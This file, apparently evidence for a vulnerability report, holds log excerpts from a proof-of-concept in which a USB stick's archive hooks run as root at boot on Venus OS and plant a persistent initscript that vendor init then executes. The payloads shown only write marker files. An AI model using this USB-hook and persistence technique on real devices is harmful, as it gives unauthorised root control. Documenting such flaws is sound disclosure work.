@@ -1,0 +1,73 @@
+# B02-08 PoC boot in QEMU (2026-12-29T02:45:38+08:00): excerpts of two raw serial logs (CR removed).
+# Guest = unmodified Venus OS v2.94: vendor kernel, vendor /sbin/init, vendor udev rules and init scripts.
+# Attacker input = USB mass-storage stick holding venus-data.tar.gz (rc/pre-hook.sh, rc/post-hook.sh, marker file).
+# ---- evidence/l1/console.txt line 133 (verbatim)
+[    3.928231] Run /sbin/init as init process
+# ---- evidence/l1/console.txt line 166 (verbatim)
+[   14.238887] scsi host0: usb-storage 1-1:1.0
+# ---- evidence/l1/console.txt line 172 (verbatim)
+[   15.384531] sd 0:0:0:0: [sda] 131072 512-byte logical blocks: (67.1 MB/64.0 MiB)
+# ---- evidence/l1/console.txt line 175 (verbatim)
+[   15.478733] sd 0:0:0:0: [sda] Attached SCSI disk
+# ---- evidence/l1/console.txt line 176 (verbatim)
+[   17.844907] EXT4-fs (sda): mounted filesystem with ordered data mode. Opts: (null)
+# ---- evidence/l1/console.txt line 193 (verbatim)
+INIT: Entering runlevel: 5
+# ---- evidence/l1/console.txt line 215 (verbatim)
+Updating /data with /media/sda/venus-data.tar.gz
+# ---- evidence/l1/guest.txt line 2 (verbatim)
+Linux cerbosgx 5.10.109-venus-8 #1 SMP Wed Apr 12 22:16:42 UTC 2023 armv7l GNU/Linux
+# ---- evidence/l1/guest.txt line 14 (verbatim)
+   8        0      65536 sda
+# ---- evidence/l1/guest.txt lines 16-17 (verbatim)
+sd_mod 36864 1 - Live 0xbf056000
+usb_storage 49152 1 - Live 0xbf067000
+# ---- evidence/l1/guest.txt line 26 (verbatim)
+-rw-r--r--    1 xuser    users          933 Dec 28 18:45 venus-data.tar.gz
+# ---- evidence/l1/guest.txt line 74 (verbatim)
+-rwxr-xr-x    1 root     root           109 Dec 28 18:45 initscript
+# ---- evidence/l1/guest.txt line 78 (verbatim)
+-rw-r--r--    1 root     root           209 Dec 28 18:45 poc-posthook-evidence.txt
+# ---- evidence/l1/guest.txt line 79 (verbatim)
+-rw-r--r--    1 root     root           384 Dec 28 18:45 poc-prehook-evidence.txt
+# ---- evidence/l1/guest.txt line 80 (verbatim)
+-rw-r--r--    1 root     root           127 Dec  2  2022 poc-unpacked-marker.txt
+# ---- evidence/l1/guest.txt lines 85-111 (verbatim)
+--- cat /data/poc-prehook-evidence.txt
+POC pre-hook.sh is executing
+date   : Mon Dec 28 18:45:42 UTC 2026
+id     : uid=0(root) gid=0(root)
+uptime : 37.13
+argv0  : /tmp/tmp.wu55eA/rc/pre-hook.sh
+exe    : /bin/bash.bash
+parent chain:
+  pid 525: sh /tmp/tmp.wu55eA/rc/pre-hook.sh 
+  pid 520: /bin/sh /etc/init.d/rc 5 
+  pid 425: /bin/sh /etc/init.d/rc 5 
+the archive was found on:
+/dev/sda /run/media/sda ext4 rw,relatime 0 0
+--- cat /data/poc-unpacked-marker.txt
+Attacker-supplied file written into /data by /etc/init.d/update-data.sh
+(venus-data.tar.gz unpacked over /data, rc/ excluded).
+--- cat /data/poc-posthook-evidence.txt
+POC post-hook.sh is executing
+id     : uid=0(root) gid=0(root)
+uptime : 37.95
+file unpacked into /data by update-data.sh:
+-rw-r--r--    1 root     root           127 Dec  2  2022 /data/poc-unpacked-marker.txt
+--- planted /data/initscript
+-rwxr-xr-x    1 root     root           109 Dec 28 18:45 /data/initscript
+#!/bin/sh
+# planted by the USB pre-hook PoC
+[ "$1" = start ] && : > /data/PERSISTENT-BACKDOOR-RAN-initscript
+# ---- evidence/l1/guest.txt lines 615-616 (verbatim)
+--- /data/PERSISTENT-BACKDOOR-RAN-initscript EXISTS: vendor init executed the planted file
+-rw-r--r--    1 root     root             0 Dec 28 18:46 /data/PERSISTENT-BACKDOOR-RAN-initscript
+# ---- evidence/l1/guest.txt lines 695-700 (verbatim)
+=== POC SUMMARY ===
+pre-hook evidence file     : present
+file unpacked into /data   : present
+post-hook evidence file    : present
+planted initscript executed: YES
+=== END POC SUMMARY ===
+# (end of excerpt)
